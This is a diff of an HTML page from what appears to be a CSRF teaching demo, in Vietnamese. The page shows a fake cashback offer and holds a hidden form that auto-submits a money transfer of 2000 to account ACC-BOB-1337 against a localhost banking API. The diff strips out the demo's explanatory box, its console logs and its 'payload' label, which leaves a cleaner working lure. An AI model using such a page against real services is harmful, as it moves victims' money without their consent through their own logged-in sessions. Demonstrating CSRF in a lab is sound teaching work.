@@ -22,24 +22,15 @@
       <h1>Ưu đãi đặc biệt!</h1>
       <p>Nhận ngay 10% hoàn tiền cho mọi giao dịch.</p>
       <p>Đang xử lý yêu cầu của bạn...</p>
-      <div style="margin-top: 1rem; padding: 1rem; background: #fef3c7; border-radius: 8px; font-size: 0.9rem;">
-        <strong>Để xem cookie được gửi:</strong><br/>
-        Mở DevTools (F12) → Tab Network → Tìm request "transfer" → Xem Headers → Request Headers → Cookie
-      </div>
     </section>
 
-    <form id="deleteForm" method="POST" action="/api/transfer">
+    <form id="deleteForm" method="POST" action="http://localhost:3000/api/transfer">
       <input type="hidden" name="amount" value="2000" />
       <input type="hidden" name="target" value="ACC-BOB-1337" />
-      <input type="hidden" name="note" value="Payload ẩn từ attacker.html" />
+      <input type="hidden" name="note" value="Transfer request" />
     </form>
     <script>
-      console.log('[CSRF DEMO] Trang attacker đã load');
-      console.log('[CSRF DEMO] Cookie hiện tại trong trình duyệt:', document.cookie || 'Không có cookie');
-      console.log('[CSRF DEMO] Khi form submit, trình duyệt sẽ tự động gửi cookie này kèm request!');
-      
       setTimeout(() => {
-        console.log('[CSRF DEMO] Đang submit form... Cookie sẽ được gửi tự động!');
         document.getElementById('deleteForm').submit();
       }, 2000);
     </script>
